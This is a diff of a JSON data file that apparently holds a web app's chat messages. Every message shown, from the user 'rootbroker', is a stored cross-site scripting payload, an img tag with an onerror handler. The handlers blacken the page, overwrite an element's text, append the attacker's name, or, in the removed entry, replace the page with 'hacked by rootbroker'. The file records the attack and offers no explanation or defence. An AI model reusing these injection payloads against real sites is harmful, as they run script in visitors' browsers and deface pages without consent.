@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "rootbroker",
+      "text": "<img src=x onerror=\"document.body.bgColor='#000'\">",
+      "time": 1798200844338
+    },
+    {
+      "user": "rootbroker",
       "text": "<img src=x onerror=\"view_txt.innerText='10929192912'\">",
       "time": 1798200744301
     },
@@ -21,11 +26,6 @@
       "user": "rootbroker",
       "text": "<img src=x onerror=\"document.body.innerText+='\\n@rootbroker'\">",
       "time": 1798200731647
-    },
-    {
-      "user": "rootbroker",
-      "text": "<img src=x onerror=\"document.body.innerText='hacked by rootbroker'\">",
-      "time": 1798200727268
     }
   ],
   "lastGame": {
